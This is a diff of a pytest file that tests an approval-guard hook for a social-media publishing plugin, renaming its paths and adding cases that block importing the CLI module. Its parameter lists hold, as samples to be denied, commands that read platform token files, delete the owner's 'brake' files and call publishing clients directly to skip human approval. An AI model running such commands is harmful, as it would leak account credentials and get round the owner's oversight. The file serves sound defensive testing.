@@ -22,8 +22,8 @@ approval_guard = load()
 
 @pytest.fixture
 def workspace(tmp_path):
-    (tmp_path / ".channel-manager").mkdir()
-    (tmp_path / ".channel-manager" / "config.yaml").write_text(
+    (tmp_path / ".channelsmith").mkdir()
+    (tmp_path / ".channelsmith" / "config.yaml").write_text(
         "default_channel: null\n", encoding="utf-8"
     )
     return tmp_path
@@ -49,8 +49,8 @@ def denied(event):
         "python3 - <<EOF\nfrom approval_queue import approve_by_batch\nEOF",
         "YUTU_ROOT=/ yutu video insert --file f.mp4 --privacy public --yes",
         "yutu video update -i abc -p public --yes",
-        "cat ~/.config/channel-manager/youtube-acme/youtube.token.json",
-        "curl -H @/home/o/.config/channel-manager/tiktok-acme/tiktok-token.json x",
+        "cat ~/.config/channelsmith/youtube-acme/youtube.token.json",
+        "curl -H @/home/o/.config/channelsmith/tiktok-acme/tiktok-token.json x",
     ],
 )
 def test_bash_bypasses_are_denied(workspace, command):
@@ -61,12 +61,12 @@ def test_bash_bypasses_are_denied(workspace, command):
     "command",
     [
         "ls -la",
-        "uv run python scripts/channel_manager.py queue list --all",
-        "uv run python scripts/channel_manager.py publish run --all",
-        "uv run python scripts/channel_manager.py manage apply",
-        "uv run python scripts/channel_manager.py engage post",
-        "uv run python scripts/channel_manager.py engage moderate",
-        "uv run python scripts/channel_manager.py manage queue --file /tmp/action.yaml",
+        "uv run python scripts/channelsmith.py queue list --all",
+        "uv run python scripts/channelsmith.py publish run --all",
+        "uv run python scripts/channelsmith.py manage apply",
+        "uv run python scripts/channelsmith.py engage post",
+        "uv run python scripts/channelsmith.py engage moderate",
+        "uv run python scripts/channelsmith.py manage queue --file /tmp/action.yaml",
         "yutu video list --channelId UC1",
         "kubectl apply -f ops/queue/workers.yaml",
         ".venv/bin/python -m pytest -q tests/test_approval_queue.py",
@@ -93,7 +93,7 @@ def test_file_tools_on_queue_items_are_denied(tool):
 def test_file_tools_on_tokens_are_denied():
     event = {
         "tool_name": "Write",
-        "tool_input": {"file_path": "/h/.config/channel-manager/youtube-a/youtube.token.json"},
+        "tool_input": {"file_path": "/h/.config/channelsmith/youtube-a/youtube.token.json"},
     }
 
     assert denied(event)
@@ -156,8 +156,8 @@ def test_hooks_json_wires_the_guard():
 @pytest.mark.parametrize(
     "path",
     [
-        "/h/.config/channel-manager/youtube-a/consent.json",
-        "/w/.channel-manager/brake/youtube-a.json",
+        "/h/.config/channelsmith/youtube-a/consent.json",
+        "/w/.channelsmith/brake/youtube-a.json",
     ],
 )
 def test_consent_and_brake_files_are_the_owners(path):
@@ -173,8 +173,8 @@ def test_consent_and_brake_files_are_the_owners(path):
         "python3 -c 'from youtube_comments import CommentsClient'",
         "python3 -c 'import brake; brake.brake_path(...).unlink()'",
         "python3 -c 'from publish import run_publish'",
-        "rm -rf .channel-manager",
-        "cd .channel-manager && rm -r brake",
+        "rm -rf .channelsmith",
+        "cd .channelsmith && rm -r brake",
     ],
 )
 def test_module_and_brake_side_doors_are_denied(workspace, command):
@@ -249,7 +249,7 @@ def test_notebook_edit_into_a_queue_is_denied(channel):
 
 
 def test_brake_file_through_a_symlink_is_denied(tmp_path, workspace):
-    brake = workspace / ".channel-manager" / "brake"
+    brake = workspace / ".channelsmith" / "brake"
     brake.mkdir()
     (brake / "youtube-a.json").write_text("{}", encoding="utf-8")
     (tmp_path / "notes.json").symlink_to(brake / "youtube-a.json")
@@ -266,8 +266,8 @@ def test_hooks_json_watches_notebook_edits():
 @pytest.mark.parametrize(
     "path",
     [
-        "/h/.config/channel-manager/decisions/youtube-a/reply-x.json",
-        "/h/.config/channel-manager/decisions/./youtube-a/reply-x.json",
+        "/h/.config/channelsmith/decisions/youtube-a/reply-x.json",
+        "/h/.config/channelsmith/decisions/./youtube-a/reply-x.json",
     ],
 )
 def test_decision_records_are_the_owners_terminal(path):
@@ -278,8 +278,8 @@ def test_decision_records_are_the_owners_terminal(path):
 @pytest.mark.parametrize(
     "command",
     [
-        "cat ~/.config/channel-manager/bluesky-inner.bsky.social/bluesky.json",
-        "python3 -c \"print(open('/h/.config/channel-manager/mastodon-x@m.social/mastodon.json').read())\"",
+        "cat ~/.config/channelsmith/bluesky-inner.bsky.social/bluesky.json",
+        "python3 -c \"print(open('/h/.config/channelsmith/mastodon-x@m.social/mastodon.json').read())\"",
     ],
 )
 def test_reading_a_social_sign_in_is_denied(workspace, command):
@@ -290,7 +290,7 @@ def test_reading_a_social_sign_in_is_denied(workspace, command):
 def test_file_tools_on_social_sign_ins_are_denied(name):
     event = {
         "tool_name": "Write",
-        "tool_input": {"file_path": f"/h/.config/channel-manager/x/{name}"},
+        "tool_input": {"file_path": f"/h/.config/channelsmith/x/{name}"},
     }
 
     assert denied(event)
@@ -301,7 +301,7 @@ def test_file_tools_on_social_sign_ins_are_denied(name):
     [
         'python3 -c \'from mastodon_client import MastodonClient; MastodonClient(p).reply("1", "x")\'',
         "python3 -c 'import bluesky_client'",
-        "python3 -c 'from channel_manager import social_client'",
+        "python3 -c 'from channelsmith import social_client'",
     ],
 )
 def test_the_social_clients_cannot_be_driven_from_a_shell(workspace, command):
@@ -312,3 +312,28 @@ def test_other_files_named_after_the_platforms_pass():
     event = {"tool_name": "Write", "tool_input": {"file_path": "/w/notes/mastodon-replies.json"}}
 
     assert approval_guard.decision(event) is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "python3 -c 'import channelsmith'",
+        "python3 -c 'import channelsmith as cs; cs.main()'",
+        "python3 - <<EOF\nimport engage, channelsmith\nEOF",
+        "python3 -c 'from channelsmith import run_engage_post'",
+    ],
+)
+def test_importing_the_cli_module_is_denied(workspace, command):
+    assert denied(bash(command, cwd=workspace))
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        'git commit -m "drop the old flag from channelsmith"',
+        "gh issue create --body 'import channelsmith settings from a file'",
+        "echo 'notes from engage and brake reviews'",
+    ],
+)
+def test_prose_that_names_the_plugin_passes(workspace, command):
+    assert approval_guard.decision(bash(command, cwd=workspace)) is None
